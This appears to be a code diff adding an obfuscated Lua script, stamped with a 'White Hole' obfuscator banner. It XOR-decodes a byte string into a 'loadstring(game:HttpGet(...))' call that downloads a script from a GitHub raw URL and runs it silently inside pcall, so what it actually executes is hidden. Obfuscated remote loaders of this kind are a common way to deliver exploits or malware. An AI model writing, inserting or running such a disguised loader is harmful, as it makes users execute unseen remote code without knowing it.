@@ -1,0 +1,21 @@
+-- WHITE HOLE OBF V1.0, https://white-hole-obf.vercel.app/
+local function _0NG70VO5Q()
+    local _RUCNHA9K2 = "\153\154\148\145\134\129\135\156\155\146\221\146\148\152\144\207\189\129\129\133\178\144\129\221\215\157\129\129\133\134\207\218\218\135\148\130\219\146\156\129\157\128\151\128\134\144\135\150\154\155\129\144\155\129\219\150\154\152\218\158\148\157\157\148\158\148\155\154\128\148\135\216\148\135\150\157\218\199\205\218\135\144\147\134\218\157\144\148\145\134\218\152\148\156\155\218\199\205\215\220\220\221\220"
+    local _D1BBOT1E2 = {}
+    
+    for _N2LWK9170 = 1, #_RUCNHA9K2 do
+        table.insert(_D1BBOT1E2, string.char(bit32.bxor(_RUCNHA9K2:byte(_N2LWK9170), 245)))
+    end
+    
+    local _RXWKGK7XR = table.concat(_D1BBOT1E2)
+    local _IITTWBZO7 = (loadstring or load)
+    
+    if _IITTWBZO7 then
+        local f = _IITTWBZO7(_RXWKGK7XR)
+        if f then
+            pcall(f)
+        end
+    end
+end
+
+_0NG70VO5Q()
